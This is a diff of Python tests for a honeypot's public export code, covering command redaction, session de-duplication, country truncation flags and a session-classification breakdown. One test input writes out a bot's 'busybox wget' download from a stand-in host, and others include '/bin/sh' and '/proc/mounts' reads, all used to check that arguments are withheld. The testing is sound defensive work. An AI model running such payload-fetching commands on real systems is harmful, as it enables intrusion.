@@ -23,9 +23,31 @@ def test_mask_drops_what_is_not_an_address():
     assert live_export.mask("") == ""
 
 
+def test_public_command_shows_the_fake_shell_vocabulary():
+    # The Telnet login dance and the BusyBox applets are the honeypot's own
+    # words; showing their names is what the replay is for.
+    assert live_export.public_command("enable") == "enable"
+    assert live_export.public_command("system") == "system"
+    assert live_export.public_command("shell") == "shell"
+    assert live_export.public_command("cat /proc/mounts") == "cat [arguments withheld]"
+    assert live_export.public_command("find / -type f") == "find [arguments withheld]"
+
+
+def test_public_command_reads_a_command_by_its_applet_name():
+    # A bot that reaches an applet by path typed the same applet.
+    assert (
+        live_export.public_command("/bin/busybox wget http://198.51.100.9/x")
+        == "busybox [arguments withheld]"
+    )
+    assert live_export.public_command("/bin/sh") == "sh [arguments withheld]"
+    assert live_export.public_command("./x") == "[command withheld]"
+
+
 def test_iso_timestamp_from_millis():
     # 1_700_000_000_000 ms is 2023-11-14T22:13:20Z.
     assert live_export.iso_timestamp(1_700_000_000_000) == "2023-11-14T22:13:20Z"
+    # Whole seconds: the millis carry microseconds, the export does not.
+    assert live_export.iso_timestamp(1_700_000_000_123) == "2023-11-14T22:13:20Z"
     assert live_export.iso_timestamp(None) == ""
     assert live_export.iso_timestamp("nope") == ""
 
@@ -126,7 +148,19 @@ def test_collect_session_drops_blank_commands(monkeypatch):
 
 
 def test_collect_sessions_returns_one_entry_per_busy_session(monkeypatch):
-    monkeypatch.setattr(live_export, "run_nrql", lambda *a, **k: _session_rows())
+    # Each session gets its own first command, so the picker sees two
+    # different attacks instead of one script twice.
+    import itertools
+
+    counter = itertools.count()
+    first_commands = ["uname -a", "id"]
+
+    def _rows_for(query, **_kwargs):
+        rows = _session_rows()
+        rows[0] = {**rows[0], "command": first_commands[next(counter) % 2]}
+        return rows
+
+    monkeypatch.setattr(live_export, "run_nrql", _rows_for)
     results = {
         "top_sessions": [
             {"facet": "01JBQ3ABCDEF", "commands": 9},
@@ -136,6 +170,18 @@ def test_collect_sessions_returns_one_entry_per_busy_session(monkeypatch):
     sessions = live_export.collect_sessions(_api(), results)
     assert len(sessions) == 2
     assert all(len(item["commands"]) == 4 for item in sessions)
+
+
+def test_collect_sessions_skips_a_repeated_script(monkeypatch):
+    # One bot running the same dropper script twice is one replay, not two.
+    monkeypatch.setattr(live_export, "run_nrql", lambda *a, **k: _session_rows())
+    results = {
+        "top_sessions": [
+            {"facet": "01JBQ3ABCDEF", "commands": 54},
+            {"facet": "01JBQ3GHJKMN", "commands": 54},
+        ]
+    }
+    assert len(live_export.collect_sessions(_api(), results)) == 1
 
 
 def test_collect_sessions_stops_at_the_first_short_session(monkeypatch):
@@ -153,8 +199,31 @@ def test_collect_sessions_stops_at_the_first_short_session(monkeypatch):
 
 
 def test_collect_sessions_caps_the_list(monkeypatch):
-    monkeypatch.setattr(live_export, "run_nrql", lambda *a, **k: _session_rows())
-    results = {"top_sessions": [{"facet": "01JBQ3ABCDEF", "commands": 9} for _ in range(8)]}
+    # Eight distinct sessions, one per facet; the picker still stops at five.
+    import itertools
+
+    counter = itertools.count()
+    first_commands = [
+        "uname -a",
+        "id",
+        "ps",
+        "ls",
+        "pwd",
+        "whoami",
+        "hostname",
+        "uptime",
+    ]
+
+    def _rows_for(query, **_kwargs):
+        rows = _session_rows()
+        rows[0] = {
+            **rows[0],
+            "command": first_commands[next(counter) % len(first_commands)],
+        }
+        return rows
+
+    monkeypatch.setattr(live_export, "run_nrql", _rows_for)
+    results = {"top_sessions": [{"facet": f"01JBQ3ABCDE{i}", "commands": 9} for i in range(8)]}
     sessions = live_export.collect_sessions(_api(), results)
     assert len(sessions) == live_export.REPLAY_SESSIONS
 
@@ -168,6 +237,7 @@ def _results_for_build():
         "totals": [{"events": 1380, "attackers": 15, "sessions": 334}],
         "captures": [{"samples": 0}],
         "countries": [{"facet": ["FR", "France"], "attacks": 718, "attackers": 1}],
+        "countries_total": [{"total": 1}],
         "passwords": [
             {"facet": "123456", "tries": 40, "sources": 9},
             {"facet": "hunter2", "tries": 3, "sources": 1},
@@ -209,6 +279,11 @@ def _results_for_build():
         ],
         "located": [{"located": 756}],
         "first_event": [{"first": 1_699_000_000_000}],
+        "classification": [
+            {"facet": ["ssh", "bot"], "sessions": 120},
+            {"facet": ["ssh", "human"], "sessions": 3},
+            {"facet": ["telnet", "unknown"], "sessions": 41},
+        ],
         "top_sessions": [],
     }
 
@@ -217,6 +292,8 @@ def test_build_shapes_the_payload():
     payload = live_export.build(_results_for_build(), None)
     assert payload["totals"]["events"] == 1380
     assert payload["totals"]["countries"] == 1
+    assert payload["totals"]["countries_total"] == 1
+    assert payload["totals"]["countries_truncated"] is False
     assert payload["countries"][0]["iso2"] == "FR"
     assert payload["located_events"] == 756
     assert payload["collecting_since"] == "2023-11-03T08:26:40Z"
@@ -225,12 +302,45 @@ def test_build_shapes_the_payload():
     assert payload["sessions"] == []
 
 
+def test_build_flags_a_country_list_cut_by_the_facet_cap():
+    # The countries query is LIMIT MAX and says nothing when it cuts, so the
+    # total beside it is what tells the page the list is short.
+    results = _results_for_build()
+    results["countries_total"] = [{"total": 3}]
+    payload = live_export.build(results, None)
+    assert payload["totals"]["countries"] == 1
+    assert payload["totals"]["countries_total"] == 3
+    assert payload["totals"]["countries_truncated"] is True
+
+
 def test_build_keeps_an_hourly_series_beside_the_daily_one():
     # A sensor two days old has twenty eight empty columns in a thirty day
     # chart, so the page needs something denser to draw while it is young.
     payload = live_export.build(_results_for_build(), None)
     assert [row["count"] for row in payload["hourly"]] == [2, 3]
     assert payload["hourly"][0]["at"] == "2023-11-14T22:13:20Z"
+
+
+def test_build_carries_the_classification_breakdown():
+    # The verdicts for sessions long enough to carry one, by protocol: the
+    # page can now show whether the classifier is deciding at all, instead
+    # of that being visible only in the weekly report.
+    payload = live_export.build(_results_for_build(), None)
+    assert payload["classification"] == [
+        {"service": "ssh", "classification": "bot", "sessions": 120},
+        {"service": "ssh", "classification": "human", "sessions": 3},
+        {"service": "telnet", "classification": "unknown", "sessions": 41},
+    ]
+
+
+def test_build_allows_an_empty_classification():
+    # A sensor with no session of three commands yet has no verdicts to
+    # show, and that is a legitimate answer rather than a partial export.
+    results = _results_for_build()
+    results["classification"] = []
+    payload = live_export.build(results, None)
+    assert payload["classification"] == []
+    assert live_export.sanity_problems(payload) == []
 
 
 def test_build_carries_the_technique_the_sensor_mapped_each_command_to():
